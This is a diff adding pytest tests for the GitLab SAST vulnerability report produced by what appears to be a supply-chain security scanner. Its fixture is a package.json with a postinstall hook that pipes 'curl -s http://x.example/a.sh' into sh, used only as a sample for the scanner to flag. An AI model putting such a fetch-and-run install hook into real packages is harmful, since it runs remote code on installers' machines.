@@ -76,6 +76,60 @@ class TestCodeQuality(GitlabAndVexFixtures):
         assert not [name for name in names if name.startswith("OPERATIONAL.")]
 
 
+class TestGitlabVulnerabilityReport(GitlabAndVexFixtures):
+    """The security report GitLab's vulnerability report reads (`artifacts: reports: sast`), beside the Code Quality one."""
+
+    HOOK = '{"name":"d","version":"1.0.0","scripts":{"postinstall":"curl -s http://x.example/a.sh | sh"}}'
+
+    @pytest.fixture
+    def flagged(self, tmp_path):
+        (tmp_path / "package.json").write_text(self.HOOK, encoding="utf-8")
+        return Scanner(Config.default().with_overrides(use_cache=False)).scan(tmp_path)
+
+    def test_it_is_a_registered_format_and_a_security_report_of_the_version_gitlab_reads(
+        self, flagged
+    ) -> None:
+        report = GitlabAndVexHelpers.render(flagged, "gitlab")
+        assert report["version"].startswith("15.")
+        assert report["scan"]["type"] == "sast" and report["scan"]["status"] == "success"
+        assert {"analyzer", "scanner", "start_time", "end_time"} <= set(report["scan"])
+
+    def test_every_vulnerability_carries_what_gitlab_requires(self, flagged) -> None:
+        vulnerabilities = GitlabAndVexHelpers.render(flagged, "gitlab")["vulnerabilities"]
+        assert vulnerabilities
+        for item in vulnerabilities:
+            assert item["category"] == "sast" and item["name"] and item["message"]
+            assert item["severity"] in {"Critical", "High", "Medium", "Low", "Info"}
+            assert item["location"]["file"] and item["location"]["start_line"] >= 1
+            assert item["identifiers"][0]["type"] == "cordon_rule_id"
+            assert item["id"] and item["scanner"]["id"]
+
+    def test_the_ids_are_stable_across_runs_and_distinct_per_finding(self, flagged) -> None:
+        first = [v["id"] for v in GitlabAndVexHelpers.render(flagged, "gitlab")["vulnerabilities"]]
+        again = [v["id"] for v in GitlabAndVexHelpers.render(flagged, "gitlab")["vulnerabilities"]]
+        assert first == again and len(set(first)) == len(first)
+
+    def test_it_names_the_same_findings_as_the_code_quality_report(self, flagged) -> None:
+        sast = {v["name"] for v in GitlabAndVexHelpers.render(flagged, "gitlab")["vulnerabilities"]}
+        quality = {e["check_name"] for e in GitlabAndVexHelpers.render(flagged, "codeclimate")}
+        assert sast == quality and sast
+
+    def test_a_scan_that_did_not_finish_says_so(self, flagged) -> None:
+        import dataclasses
+
+        report = GitlabAndVexHelpers.render(dataclasses.replace(flagged, complete=False), "gitlab")
+        assert report["scan"]["status"] == "failure"
+
+    def test_the_format_is_written_to_a_file_by_the_command_line(self, tmp_path) -> None:
+        from cordon_scanner.cli.main import CommandLine
+
+        (tmp_path / "package.json").write_text(self.HOOK, encoding="utf-8")
+        out = tmp_path / "gl-sast-report.json"
+        args = ["scan", str(tmp_path), "--offline", "--format", f"gitlab:{out}", "--quiet"]
+        CommandLine.main(args)
+        assert json.loads(out.read_text(encoding="utf-8"))["vulnerabilities"]
+
+
 class TestVex(GitlabAndVexFixtures):
     def test_it_is_a_cyclonedx_document(self, scanned) -> None:
         document = GitlabAndVexHelpers.render(scanned, "vex")
